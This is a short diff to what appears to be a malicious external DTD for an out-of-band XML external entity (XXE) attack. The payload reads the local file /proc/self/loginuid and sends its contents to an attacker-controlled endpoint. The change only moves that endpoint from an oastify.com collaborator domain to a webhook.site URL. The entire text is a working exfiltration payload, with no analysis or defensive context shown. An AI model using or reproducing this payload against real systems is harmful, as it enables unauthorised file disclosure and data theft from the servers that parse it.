@@ -1,4 +1,4 @@
 <!ENTITY % file SYSTEM "file:///proc/self/loginuid">
-<!ENTITY % eval "<!ENTITY &#x25; exfiltrate SYSTEM 'https://an11xntnjetohid9mzytp6aei5owcm0b.oastify.com/exfil?xxe=%file;'>">
+<!ENTITY % eval "<!ENTITY &#x25; exfiltrate SYSTEM 'https://webhook.site/7a5592a0-eb45-4bf3-ad04-eb0bcd547b8e/exfil?xxe=%file;'>">
 %eval;
 %exfiltrate;
